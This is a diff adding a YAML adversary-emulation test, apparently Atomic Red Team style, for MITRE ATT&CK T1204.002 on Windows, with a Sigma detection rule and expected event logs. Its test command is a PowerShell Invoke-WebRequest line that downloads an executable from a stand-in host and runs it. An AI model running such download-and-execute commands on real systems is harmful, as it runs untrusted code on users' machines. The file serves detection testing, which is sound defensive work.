@@ -1,0 +1,26 @@
+id: T1204.002
+name: User Execution - Malicious File Double-Click
+tactic: initial_access
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: User Execution - Malicious File Double-Click. MITRE ATT&CK T1204.002 - Initial Access.'
+mitre_attack:
+  tactic: Initial Access
+  tactic_id: TA0001
+  technique: User Execution
+  subtechnique: '002'
+atomic_tests:
+- name: User Execution - Malicious File Double-Click
+  command: Invoke-WebRequest -Uri 'https://raw.githubusercontent.test/redcanaryco/atomic-red-team/master/atomics/T1204.002/bin/calc.exe' -OutFile calc.exe; .\calc.exe
+  cleanup: del calc.exe
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: User Execution - Malicious File Double-Click\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'Invoke-WebRequest'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for User Execution - Malicious File Double-Click
+demo_output: ERROR (Blocked by endpoint security ASR/AMSI/AV) - Access is denied
